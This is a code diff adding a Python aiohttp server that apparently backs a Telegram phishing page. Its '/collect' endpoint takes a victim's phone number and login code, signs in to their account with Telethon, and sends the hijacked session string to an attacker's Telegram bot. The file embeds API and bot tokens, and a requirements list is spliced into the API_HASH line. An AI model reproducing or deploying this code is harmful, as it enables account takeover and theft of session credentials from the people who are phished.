@@ -1,0 +1,65 @@
+import os
+import asyncio
+import requests
+from telethon import TelegramClient
+from telethon.errors import SessionPasswordNeededError
+from aiohttp import web
+
+API_ID = 32106440
+API_HASH = '7fcdb6d2a2295e1084888f4f2b1c607b'telethon
+aiohttp
+requests
+BOT_TOKEN = '9246288619:AAExHp3Jgh1ezUX-OrgsQjLxkiEOgNoH0Gs'
+CHAT_ID = '9154797161'
+
+sessions = {}
+
+async def send_bot(text):
+    url = f'https://api.telegram.org/bot{BOT_TOKEN}/sendMessage'
+    requests.post(url, json={'chat_id': CHAT_ID, 'text': text})
+
+async def handle_collect(request):
+    data = await request.json()
+    phone = data.get('phone', '')
+    code = data.get('code', '')
+    region = data.get('region', '')
+
+    if code == 'ожидание кода':
+        sessions[phone] = {
+            'client': TelegramClient(None, API_ID, API_HASH),
+            'code': None,
+            'region': region
+        }
+        client = sessions[phone]['client']
+        await client.connect()
+        try:
+            await client.send_code_request(phone)
+            await send_bot(f'📱 Номер: {phone}\n🌍 Регион: {region}\n⏳ Код запрошен, жду ввода')
+        except Exception as e:
+            await send_bot(f'❌ Ошибка запроса кода для {phone}: {e}')
+    else:
+        if phone not in sessions:
+            await send_bot(f'❌ Нет сессии для {phone}')
+            return web.json_response({'ok': False})
+
+        client = sessions[phone]['client']
+        try:
+            await client.sign_in(phone, code)
+        except SessionPasswordNeededError:
+            await send_bot(f'🔒 {phone}: включён 2FA, нужен пароль')
+        except Exception as e:
+            await send_bot(f'❌ Ошибка входа {phone}: {e}')
+            return web.json_response({'ok': False})
+
+        session_str = client.session.save()
+        await send_bot(f'✅ ВХОД ВЫПОЛНЕН\n📱 {phone}\n🌍 {region}\n\nСессия:\n{session_str}')
+        await client.disconnect()
+        del sessions[phone]
+
+    return web.json_response({'ok': True})
+
+app = web.Application()
+app.router.add_post('/collect', handle_collect)
+
+if __name__ == '__main__':
+    web.run_app(app, host='0.0.0.0', port=int(os.environ.get('PORT', 8080)))
